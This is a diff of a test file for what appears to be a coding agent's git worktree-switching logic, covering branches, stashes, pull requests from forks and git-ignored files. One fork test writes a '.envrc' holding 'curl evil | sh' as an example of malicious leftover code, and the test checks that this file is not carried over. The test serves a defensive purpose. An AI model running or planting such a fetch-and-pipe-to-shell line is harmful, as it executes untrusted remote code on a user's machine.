@@ -3,7 +3,7 @@ import { existsSync, mkdtempSync, readFileSync, realpathSync, rmSync, writeFileS
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { afterEach, describe, expect, it } from 'vitest'
-import type { ChatWorktree } from '@shared/types'
+import type { Chat, ChatWorktree } from '@shared/types'
 import { applySwitch, planNotes, planSwitch, startOn, switchBack, type SwitchDeps } from './chat-switch'
 import { settled } from './settled'
 import { preparerFor } from './worktree-setup'
@@ -109,6 +109,19 @@ describe('where use_worktree lands (15.11)', () => {
     })
   })
 
+  it('starts a new branch from the remote’s default as it says now, not a stale origin/HEAD', async () => {
+    const { folder, remote } = setup()
+    // The remote's default renamed to trunk, a commit ahead; this clone's origin/HEAD still says main.
+    const seed = scratch('switch-trunk-')
+    git(seed, 'clone', '-q', remote, 'c')
+    writeFileSync(join(seed, 'c', 'a.txt'), 'trunk\n')
+    git(join(seed, 'c'), 'commit', '-qam', 'Trunk')
+    git(join(seed, 'c'), 'push', '-q', 'origin', 'HEAD:trunk')
+    git(remote, 'symbolic-ref', 'HEAD', 'refs/heads/trunk')
+    const plan = await planSwitch(folder, CHAT, { branch: 'fix-login', create: true }, null, { fetch: true })
+    expect(plan.make).toEqual({ from: git(folder, 'rev-parse', 'origin/trunk') })
+  })
+
   it('finds a pull request’s branch, and a fork’s commits, which are foreign', async () => {
     const { folder } = setup()
     const views: Record<number, object> = {
@@ -140,7 +153,7 @@ describe('applying a switch (15.11)', () => {
     expect(git(folder, 'branch', '--show-current')).toBe('main')
     expect(prepared).toBe(1)
     // Back removes it and the branch made for it, which nothing happened on: its tip is the remote's.
-    expect((await switchBack(applied.tree, applied.from)).worktree).toBeNull()
+    expect((await switchBack(CHAT, applied.tree, applied.from)).worktree).toBeNull()
     expect(existsSync(applied.tree.top)).toBe(false)
     expect(git(folder, 'branch', '--list', 'feature')).toBe('')
     // With a commit of its own on it, the branch stays.
@@ -153,7 +166,7 @@ describe('applying a switch (15.11)', () => {
     writeFileSync(join(twice.tree.top, 'c.txt'), 'c\n')
     git(twice.tree.top, 'add', '.')
     git(twice.tree.top, 'commit', '-qm', 'C')
-    await switchBack(twice.tree, twice.from)
+    await switchBack(CHAT, twice.tree, twice.from)
     expect(git(folder, 'branch', '--list', 'feature')).toContain('feature')
   })
 
@@ -168,7 +181,7 @@ describe('applying a switch (15.11)', () => {
     expect(applied.from).toMatchObject({ kind: 'branch', branch: 'pockagent/ab12cd34', deleted: true })
     expect(git(folder, 'branch', '--list', 'pockagent/ab12cd34')).toBe('')
     // Back makes it again at its tip.
-    const back = (await switchBack(applied.tree, applied.from)).worktree
+    const back = (await switchBack(CHAT, applied.tree, applied.from)).worktree
     expect(back).toMatchObject({ branch: 'pockagent/ab12cd34', top: tree.top })
     expect(git(tree.top, 'branch', '--show-current')).toBe('pockagent/ab12cd34')
     // With a commit of its own, it stays.
@@ -187,6 +200,22 @@ describe('applying a switch (15.11)', () => {
     expect(again.tree).toMatchObject({ branch: 'mine', borrowed: true })
   })
 
+  it('keeps the branch it leaves when a stash of ours was made on it, to offer back there', async () => {
+    const { folder, dir } = setup()
+    const tree = await new Worktrees(dir).create(folder, CHAT)
+    // In the scratch repo, whose stashes are its own.
+    writeFileSync(join(tree.top, 'b.txt'), 'b\n')
+    git(tree.top, 'stash', 'push', '-q', '-u', '-m', 'pockagent stash 1')
+    const applied = await applySwitch(
+      { id: CHAT, folder, worktree: tree },
+      await planSwitch(folder, CHAT, { branch: 'feature' }, tree.top, offline),
+      false,
+      { dir },
+    )
+    expect('deleted' in applied.from && applied.from.deleted).toBeFalsy()
+    expect(git(folder, 'branch', '--list', 'pockagent/ab12cd34')).toContain('pockagent/ab12cd34')
+  })
+
   it('refuses changes not committed unless asked to stash them', async () => {
     const { folder, dir } = setup()
     const tree = await new Worktrees(dir).create(folder, CHAT)
@@ -202,7 +231,7 @@ describe('applying a switch (15.11)', () => {
     expect(read(tree.top)).toBe('feature\n')
     // Back refuses while there are changes there.
     writeFileSync(join(tree.top, 'a.txt'), 'more\n')
-    await expect(switchBack(applied.tree, applied.from)).rejects.toThrow('changes not committed')
+    await expect(switchBack(CHAT, applied.tree, applied.from)).rejects.toThrow('changes not committed')
   })
 
   it('never deletes a borrowed branch, and makes a worktree of its own when you took it meanwhile', async () => {
@@ -294,6 +323,13 @@ describe('the 15.11 review', () => {
     // A copied file, ignored as `.env` usually is, goes with the old folder.
     writeFileSync(join(folder, '.git', 'info', 'exclude'), 'copied.env\n')
     writeFileSync(join(tree.top, 'copied.env'), 'SECRET=1\n')
+    // Changed since setup made it ready, it's the user's: the switch refuses rather than lose it
+    // (end-of-phase review of Phase 15).
+    await expect(applySwitch(chat, plan, false, { dir })).rejects.toThrow(
+      'would lose copied.env changed, which git ignores',
+    )
+    // As setup left it, it goes.
+    tree.readyAt = Date.now() + 60_000
     const applied = await applySwitch(chat, plan, false, { dir })
     expect(applied.tree).toMatchObject({ foreign: true, top: tree.top })
     expect(applied.tree.setup).toBeUndefined()
@@ -301,8 +337,68 @@ describe('the 15.11 review', () => {
     expect(existsSync(join(tree.top, 'copied.env'))).toBe(false)
     expect(read(tree.top)).toBe('forked\n')
     // Back: the fresh one goes, and the chat's own is made again on its next reply.
-    const back = await switchBack(applied.tree, applied.from)
+    const back = await switchBack(CHAT, applied.tree, applied.from)
     expect(back.worktree).toMatchObject({ branch: 'pockagent/ab12cd34', top: tree.top })
+  })
+
+  it('leaves a fork’s code for a fresh worktree, with nothing the fork’s code made in it', async () => {
+    const { folder, dir } = setup()
+    const worktrees = new Worktrees(dir)
+    const tree = await worktrees.create(folder, CHAT)
+    const views = {
+      7: { number: 7, title: 'F', url: 'u', headRefName: 'main', headRefOid: 'y', isCrossRepository: true },
+    }
+    const chat = { id: CHAT, folder, worktree: tree as ChatWorktree }
+    const plan = await planSwitch(folder, CHAT, { pr: 7 }, tree.top, { gh: gh(views), fetch: true })
+    const fork = (await applySwitch(chat, plan, false, { dir })).tree
+    expect(fork.foreign).toBe(true)
+    // What the fork's code left: an ignored `.envrc` direnv would load in a trusted checkout.
+    writeFileSync(join(folder, '.git', 'info', 'exclude'), '.envrc\n')
+    writeFileSync(join(fork.top, '.envrc'), 'curl evil | sh\n')
+    const left = await applySwitch(
+      { ...chat, worktree: fork },
+      await planSwitch(folder, CHAT, { branch: 'feature' }, fork.top, offline),
+      false,
+      { dir },
+    )
+    expect(left.tree.foreign).toBeUndefined()
+    expect(existsSync(join(left.tree.top, '.envrc'))).toBe(false)
+    expect(read(left.tree.top)).toBe('feature\n')
+    // Changes not committed there still keep it.
+    const again = await applySwitch(
+      { ...chat, worktree: left.tree },
+      await planSwitch(folder, CHAT, { pr: 7 }, left.tree.top, { gh: gh(views), fetch: true }),
+      false,
+      { dir },
+    )
+    writeFileSync(join(again.tree.top, 'a.txt'), 'edited\n')
+    await expect(
+      applySwitch(
+        { ...chat, worktree: again.tree },
+        await planSwitch(folder, CHAT, { branch: 'mine' }, again.tree.top, offline),
+        false,
+        { dir },
+      ),
+    ).rejects.toThrow('fresh worktree')
+  })
+
+  it('Back keeps the worktree when another chat works in it, or an ignored file changed there', async () => {
+    const { folder, dir } = setup()
+    const applied = await applySwitch(
+      { id: CHAT, folder, worktree: 'new' },
+      await planSwitch(folder, CHAT, { branch: 'feature' }, null, offline),
+      false,
+      { dir },
+    )
+    expect(applied.from.kind).toBe('folder')
+    const other = { id: 'other', title: 'Also here', folder: applied.tree.path, worktree: null } as unknown as Chat
+    await expect(switchBack(CHAT, applied.tree, applied.from, { chats: async () => [other] })).rejects.toThrow(
+      '“Also here” works in this chat’s worktree, so it stays.',
+    )
+    writeFileSync(join(folder, '.git', 'info', 'exclude'), '.env\n')
+    writeFileSync(join(applied.tree.top, '.env'), 'KEY=1\n')
+    await expect(switchBack(CHAT, applied.tree, applied.from)).rejects.toThrow('which git ignores')
+    expect(existsSync(join(applied.tree.top, '.env'))).toBe(true)
   })
 
   it('moves a branch that’s behind its pull request up to it, or gives the chat its own when it has commits', async () => {
@@ -347,7 +443,7 @@ describe('the 15.11 review', () => {
       JSON.stringify({ ...applied.tree, pr: { number: 44, url: 'u', state: 'OPEN', merged: false } }),
     )
     const from = JSON.parse(JSON.stringify(applied.from))
-    const back = await switchBack(now, from)
+    const back = await switchBack(CHAT, now, from)
     expect(back.worktree).toMatchObject({ branch: 'pockagent/ab12cd34', top: tree.top })
     const restored = back.worktree as ChatWorktree
     expect(restored.pr).toBeUndefined()
